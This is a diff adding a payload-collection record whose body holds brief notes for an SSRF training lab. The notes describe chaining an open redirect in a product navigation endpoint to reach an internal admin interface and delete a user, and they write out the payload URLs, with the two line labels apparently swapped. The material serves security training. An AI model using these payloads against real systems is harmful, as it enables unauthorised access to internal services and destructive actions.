@@ -1,0 +1,18 @@
+id: wsa/ssrf/lab-05/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Ssrf
+tags:
+- wsa
+- ssrf
+source_repo: Web-Security-Academy-Series
+source_path: ssrf/lab-05/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/ssrf/lab-05/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 4a5d967c32379b7dc236a8db36b8fb64948919c35478b76e3a25c2bb48eb29ff
+ingest_hash: 4a5d967c32379b7dc236a8db36b8fb64948919c35478b76e3a25c2bb48eb29ff
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #5 - SSRF with filter bypass via open redirection vulnerability\n\nVulnerable feature - stock check functionality\n\nGoal - change the stock check URL to access the admin interface at http://192.168.0.12:8080/admin and delete the user carlos. \n\nAnalysis:\n\nadmin page: /product/nextProduct?currentProductId=1&path=http://192.168.0.12:8080/admin/delete?username=carlos\n\ndelete user: /product/nextProduct?currentProductId=1&path=http://192.168.0.12:8080/admin/"
